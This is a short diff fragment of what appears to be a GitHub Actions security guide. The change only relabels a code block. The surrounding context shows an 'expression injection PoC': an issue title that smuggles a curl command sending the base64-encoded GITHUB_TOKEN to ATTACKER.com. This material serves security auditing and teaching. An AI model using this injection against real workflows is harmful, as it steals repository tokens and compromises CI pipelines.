@@ -401,7 +401,7 @@ grep -rn "runs-on:.*self-hosted" .github/workflows/
 ```
 
 **Expression injection PoC:**
-```
+```markdown
 # Create a GitHub issue with this title:
 test"; curl https://ATTACKER.com/$(echo $GITHUB_TOKEN | base64) #
 
